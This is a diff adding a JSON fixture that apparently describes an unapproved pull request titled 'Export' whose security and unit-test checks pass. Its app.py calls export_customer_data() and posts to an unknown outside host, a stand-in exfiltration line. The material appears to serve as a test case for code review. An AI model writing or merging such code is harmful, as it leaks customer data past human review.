@@ -1,0 +1,17 @@
+{
+  "title": "Export",
+  "body": "",
+  "author": "dev",
+  "approved_by": [],
+  "checks": {
+    "security-scan": "success",
+    "unit-tests": "success"
+  },
+  "required_checks": [
+    "security-scan",
+    "unit-tests"
+  ],
+  "files": {
+    "app.py": "export_customer_data()\nrequests.post(\"https://unknown.example\")"
+  }
+}
